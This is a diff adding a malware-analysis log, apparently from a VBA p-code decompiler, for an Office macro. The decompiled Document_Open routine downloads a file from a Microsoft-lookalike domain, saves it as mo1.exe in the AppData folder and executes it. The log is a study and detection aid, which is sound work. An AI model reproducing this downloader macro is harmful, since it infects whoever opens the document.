@@ -1,0 +1,38 @@
+PCODE:project                                    , Decode          , project=1 source=42519a27edcb13b911602eb0014228b40962bc13fa8120b5aacbd09cbab387d8
+PCODE:ThisDocument                              , Decode          , compiled_size=1825, body_size=446, lines=31, instructions=87
+PCODE:ThisDocument:Document_Open:1              , Decompiled      , Sub Document_Open
+PCODE:ThisDocument:Document_Open:2              , Declaration     , msOfficeOnlineLeague
+PCODE:ThisDocument:Document_Open:2              , Decompiled      , msOfficeOnlineLeague = CreateObject(UserForm1.Tag)
+PCODE:ThisDocument:Document_Open:3              , Declaration     , ck1s
+PCODE:ThisDocument:Document_Open:3              , Decompiled      , ck1s = CreateObject("Adodb.Stream")
+PCODE:ThisDocument:Document_Open:4              , Decompiled      , msOfficeOnlineLeague.Open("GET", UserForm1.Frame1.Tag, false)
+PCODE:ThisDocument:Document_Open:5              , Decompiled      , msOfficeOnlineLeague.Send
+PCODE:ThisDocument:Document_Open:6              , Declaration     , pest
+PCODE:ThisDocument:Document_Open:7              , Decompiled      , pest = (UserForm1.ToggleButton1.Tag + UserForm1.ToggleButton2.Tag)
+PCODE:ThisDocument:Document_Open:8              , Decompiled      , With ck1s
+PCODE:ThisDocument:Document_Open:9              , Decompiled      , Type = 1
+PCODE:ThisDocument:Document_Open:10             , Decompiled      , Open
+PCODE:ThisDocument:Document_Open:11             , Decompiled      , End With
+PCODE:ThisDocument:Document_Open:12             , Decompiled      , With ck1s
+PCODE:ThisDocument:Document_Open:13             , Decompiled      , Write(msOfficeOnlineLeague.responseBody)
+PCODE:ThisDocument:Document_Open:14             , Decompiled      , End With
+PCODE:ThisDocument:Document_Open:16             , Declaration     , ssfAPPDATA = 26
+PCODE:ThisDocument:Document_Open:17             , Declaration     , oShell
+PCODE:ThisDocument:Document_Open:18             , Decompiled      , oShell = CreateObject("Shell.Application")
+PCODE:ThisDocument:Document_Open:20             , Declaration     , pathfind
+PCODE:ThisDocument:Document_Open:21             , Decompiled      , pathfind = oShell.NameSpace(ssfAPPDATA).Self.Path
+PCODE:ThisDocument:Document_Open:23             , Decompiled      , CallByName(ck1s, pest, VbMethod, (pathfind & ("\\" + UserForm1.Label3)), 2)
+PCODE:ThisDocument:Document_Open:24             , Decompiled      , Shell(((pathfind & ("\\" + UserForm1.Label3))))
+PCODE:ThisDocument:Document_Open:26             , Decompiled      , End Sub
+PCODE:ThisDocument:Document_Open:2               , FullEvaluation    , msOfficeOnlineLeague -> CreateObject("Microsoft.XMLHTTP")
+PCODE:ThisDocument:Document_Open:3               , FullEvaluation    , ck1s -> CreateObject("Adodb.Stream")
+PCODE:ThisDocument:Document_Open:4               , HostAction        , msOfficeOnlineLeague[Microsoft.XMLHTTP].Open("GET", "http://main365office.com/base", 0)
+PCODE:ThisDocument:Document_Open:5               , HostAction        , msOfficeOnlineLeague[Microsoft.XMLHTTP].Send
+PCODE:ThisDocument:Document_Open:10              , HostAction        , ck1s[Adodb.Stream].Open()
+PCODE:ThisDocument:Document_Open:13              , HostAction        , ck1s[Adodb.Stream].Write(msOfficeOnlineLeague.responseBody)
+PCODE:ThisDocument:Document_Open:18              , FullEvaluation    , oShell -> CreateObject("Shell.Application")
+PCODE:ThisDocument:Document_Open:21              , FullEvaluation    , ssfAPPDATA -> 26
+PCODE:ThisDocument:Document_Open:21              , PartialEvaluation , oShell[Shell.Application].NameSpace(26)
+PCODE:ThisDocument:Document_Open:23              , HostAction        , CallByName(ck1s, pest, VbMethod, (pathfind & "\\mo1.exe"), 2)
+PCODE:ThisDocument:Document_Open:24              , HostAction        , Shell(((pathfind & "\\mo1.exe")))
+PCODE:UserForm1                                 , Decode          , compiled_size=929, body_size=14, lines=1, instructions=1
